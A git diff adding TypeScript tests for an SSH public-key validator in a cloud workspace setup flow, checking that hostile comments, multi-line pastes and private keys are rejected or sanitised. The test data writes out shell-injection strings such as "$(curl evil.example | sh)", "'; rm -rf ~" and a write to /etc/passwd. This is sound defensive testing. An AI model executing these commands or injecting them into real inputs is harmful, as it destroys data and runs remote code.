@@ -1,6 +1,8 @@
-import { strictEqual } from "node:assert/strict";
+import { deepStrictEqual, strictEqual } from "node:assert/strict";
+import { generateKeyPairSync } from "node:crypto";
 import { describe, it } from "node:test";
 import {
+  parsePublicKey,
   isCloudAddWorkspaceArgs,
   isCloudAdoptArgs,
   isCloudComputerDraft,
@@ -87,5 +89,134 @@ describe("配置与新建的入参", () => {
     strictEqual(isCloudSetNameArgs({ computerId: "../x", name: "Alex" }), false);
     strictEqual(isCloudAdoptArgs({ computerId: "gpubox", personId: "0123456789abcdef0123456789abcdef" }), true);
     strictEqual(isCloudAdoptArgs({ computerId: "gpubox", personId: "Alex" }), false);
+  });
+});
+
+/** SSH 线格式的一个字段：4 字节大端长度 + 内容 */
+function field(content: string | Buffer): Buffer {
+  const bytes = typeof content === "string" ? Buffer.from(content) : content;
+  const length = Buffer.alloc(4);
+  length.writeUInt32BE(bytes.length);
+  return Buffer.concat([length, bytes]);
+}
+
+/** 公钥本体：类型名字段 + 其余字段，base64 */
+function wire(type: string, ...rest: (string | Buffer)[]): string {
+  return Buffer.concat([field(type), ...rest.map(field)]).toString("base64");
+}
+
+/** 一把真的 ed25519 公钥（本进程现生成，只用公钥那一半） */
+function realEd25519(): string {
+  const der = generateKeyPairSync("ed25519").publicKey.export({ format: "der", type: "spki" });
+  return `ssh-ed25519 ${wire("ssh-ed25519", der.subarray(der.length - 32))}`;
+}
+
+/** 校验通过的一行只能由这些字符组成：拼进单引号（POSIX 与 PowerShell）都不会提前闭合、不会被展开 */
+const SAFE_LINE = /^[A-Za-z0-9@._+=:,/ -]+$/;
+
+describe("公钥校验（搭建引导：队友贴来的、本机读到的都走它）", () => {
+  const ed = realEd25519();
+  const rsa = `ssh-rsa ${wire("ssh-rsa", Buffer.from([1, 0, 1]), Buffer.alloc(257, 7))}`;
+
+  it("认的类型都能过；注释是 user@host 这类安全字符时原样保留，首尾空白与末尾换行不算多行", () => {
+    deepStrictEqual(parsePublicKey(`${ed} alex@laptop\n`), { ok: true, line: `${ed} alex@laptop`, commentDropped: false });
+    deepStrictEqual(parsePublicKey(`  ${rsa}  `), { ok: true, line: rsa, commentDropped: false });
+    deepStrictEqual(parsePublicKey(`${rsa}\tAlex Lin laptop`), { ok: true, line: `${rsa} Alex Lin laptop`, commentDropped: false });
+    for (const line of [
+      `ecdsa-sha2-nistp256 ${wire("ecdsa-sha2-nistp256", "nistp256", Buffer.alloc(65, 4))}`,
+      `ecdsa-sha2-nistp384 ${wire("ecdsa-sha2-nistp384", "nistp384", Buffer.alloc(97, 4))}`,
+      `ecdsa-sha2-nistp521 ${wire("ecdsa-sha2-nistp521", "nistp521", Buffer.alloc(133, 4))}`,
+      `sk-ssh-ed25519@openssh.com ${wire("sk-ssh-ed25519@openssh.com", Buffer.alloc(32, 5), "ssh:")}`,
+      `sk-ecdsa-sha2-nistp256@openssh.com ${wire("sk-ecdsa-sha2-nistp256@openssh.com", "nistp256", Buffer.alloc(65, 4), "ssh:")}`,
+    ]) {
+      deepStrictEqual(parsePublicKey(line), { ok: true, line, commentDropped: false }, line);
+    }
+  });
+
+  it("注释里有引号、$()、反引号、分号、弯引号、控制字符：整段注释丢掉，密钥照用，拼出的一行只剩安全字符", () => {
+    const hostile = [
+      "'; rm -rf ~; echo '",
+      "$(curl evil.example | sh)",
+      "`reboot`",
+      "a;b",
+      "x' >> /etc/passwd; '",
+      "\u2018smart\u2019",
+      "\"double\"",
+      "back\\slash",
+      "${HOME}",
+      "tab\tinside && touch x",
+      "nul\u0000byte",
+      "bell\u0007",
+      "a".repeat(101),
+    ];
+    for (const comment of hostile) {
+      const parsed = parsePublicKey(`${ed} ${comment}`);
+      deepStrictEqual(parsed, { ok: true, line: ed, commentDropped: true }, JSON.stringify(comment));
+    }
+  });
+
+  it("换行（含 \\r 与 Unicode 行 / 段分隔符）藏在注释里、或一次贴两把：多行，不出命令", () => {
+    for (const text of [`${ed} a\nrm -rf ~`, `${ed} a\rrm -rf ~`, `${ed} a\u2028b`, `${ed} a\u2029b`, `${ed}\n${rsa}`]) {
+      deepStrictEqual(parsePublicKey(text), { ok: false, problem: "multi-line" }, JSON.stringify(text));
+    }
+  });
+
+  it("类型不认：DSA、带 command= 等选项前缀的 authorized_keys 行、随便一段话、只有本体", () => {
+    for (const text of [
+      `ssh-dss ${wire("ssh-dss", Buffer.alloc(40), Buffer.alloc(20), Buffer.alloc(40), Buffer.alloc(40))}`,
+      `command="sh -c 'id'" ${ed}`,
+      `no-pty ${ed}`,
+      "hello world",
+      ed.split(" ")[1] ?? "",
+      "$(reboot) ssh-ed25519",
+    ]) {
+      deepStrictEqual(parsePublicKey(text), { ok: false, problem: "unknown-type" }, text);
+    }
+  });
+
+  it("本体坏了：不是 base64、混进引号或 $()、长度不对、只有类型、类型与本体里写的不一致（复制残缺 / 拼错）", () => {
+    const body = ed.split(" ")[1] ?? "";
+    for (const text of [
+      "ssh-ed25519",
+      "ssh-ed25519 AAAA",
+      `ssh-ed25519 ${body}'$(reboot)'`,
+      `ssh-ed25519 ${body.slice(0, -1)}`,
+      `ssh-ed25519 ${body.slice(0, 40)}`,
+      `ssh-ed25519 ${body}\`whoami\``,
+      `ssh-rsa ${body}`,
+      `ssh-ed25519 ${wire("ssh-ed25519x", Buffer.alloc(32))}`,
+      `ssh-ed25519 ${wire("ssh-ed25519", Buffer.alloc(31))}`,
+      `ssh-ed25519 ${wire("ssh-ed25519", Buffer.alloc(32), "extra")}`,
+      `ssh-ed25519 ${Buffer.concat([field("ssh-ed25519"), Buffer.from([0, 0, 0, 32, 1, 2])]).toString("base64")}`,
+    ]) {
+      deepStrictEqual(parsePublicKey(text), { ok: false, problem: "bad-body" }, text);
+    }
+  });
+
+  it("私钥（PEM、OpenSSH、PuTTY 格式，哪怕夹在别的字里）单独报，不当公钥", () => {
+    for (const text of [
+      "-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAA\n-----END OPENSSH PRIVATE KEY-----",
+      "-----BEGIN RSA PRIVATE KEY-----\nMIIE\n-----END RSA PRIVATE KEY-----",
+      "-----BEGIN PRIVATE KEY-----\nMC4CAQ\n-----END PRIVATE KEY-----",
+      "-----BEGIN EC PRIVATE KEY-----",
+      `here is my key: -----BEGIN OPENSSH PRIVATE KEY----- ${ed}`,
+      "PuTTY-User-Key-File-3: ssh-ed25519\nEncryption: none",
+    ]) {
+      deepStrictEqual(parsePublicKey(text), { ok: false, problem: "private-key" }, text.slice(0, 30));
+    }
+  });
+
+  it("空、过长", () => {
+    deepStrictEqual(parsePublicKey("  \n "), { ok: false, problem: "empty" });
+    deepStrictEqual(parsePublicKey(`ssh-rsa ${"A".repeat(20000)}`), { ok: false, problem: "too-long" });
+  });
+
+  it("凡是通过的，拼出的一行只有安全字符", () => {
+    const inputs = [`${ed} 'x'`, `${ed} $(x)`, `${rsa} a@b`, `${ed} ok name`, `${rsa}  \u00a0weird`];
+    for (const text of inputs) {
+      const parsed = parsePublicKey(text);
+      strictEqual(parsed.ok, true, text);
+      if (parsed.ok) strictEqual(SAFE_LINE.test(parsed.line), true, parsed.line);
+    }
   });
 });
